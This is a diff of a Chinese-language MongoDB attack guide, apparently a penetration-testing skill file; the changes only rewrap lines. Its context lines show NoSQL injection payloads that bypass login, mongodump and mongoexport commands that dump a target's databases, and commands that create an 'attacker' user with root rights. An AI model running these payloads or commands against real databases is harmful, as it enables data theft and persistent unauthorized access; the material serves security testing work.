@@ -10,11 +10,13 @@ metadata:
 
 **放弃之前，先谷歌一下如何解决这个问题。**
 
-MongoDB 默认监听 27017 端口且早期版本无需认证，暴露在网络上时面临完整数据泄露风险。同时，使用 MongoDB 的 Web 应用普遍存在 NoSQL 注入漏洞。
+MongoDB 默认监听 27017 端口且早期版本无需认证，暴露在网络上时面临完整数据泄露风险。同时，使用 MongoDB 的 Web 应用普遍存在
+NoSQL 注入漏洞。
 
 ## ⛔ 深入参考（必读）
 
-- 完整利用命令和 payload → 读 [references/attack-techniques.md](references/attack-techniques.md)
+- 完整利用命令和 payload → 读
+  [references/attack-techniques.md](references/attack-techniques.md)
 
 ---
 
@@ -162,7 +164,8 @@ username=admin&password[$regex]=.*
 {"$where": "if(this.username=='admin'){sleep(5000);return true}"}
 ```
 
-→ 读 [references/attack-techniques.md](references/attack-techniques.md) 获取完整 NoSQL 注入 payload
+→ 读 [references/attack-techniques.md](references/attack-techniques.md) 获取完整
+NoSQL 注入 payload
 
 ---
 
@@ -200,7 +203,8 @@ mongoexport --host TARGET --port 27017 -d database_name -c collection_name --out
 mongodump --host TARGET --port 27017 -u admin -p password --authenticationDatabase admin --out /tmp/mongodb-dump
 ```
 
-→ 读 [references/attack-techniques.md](references/attack-techniques.md) 获取完整数据导出命令
+→ 读 [references/attack-techniques.md](references/attack-techniques.md)
+获取完整数据导出命令
 
 ---
 
@@ -234,7 +238,8 @@ db.createUser({user: "attacker", pwd: "password", roles: [{role: "userAdminAnyDa
 db.grantRolesToUser("attacker", [{role: "root", db: "admin"}])
 ```
 
-→ 读 [references/attack-techniques.md](references/attack-techniques.md) 获取完整 JS 执行与提权命令
+→ 读 [references/attack-techniques.md](references/attack-techniques.md) 获取完整 JS
+执行与提权命令
 
 ---
 
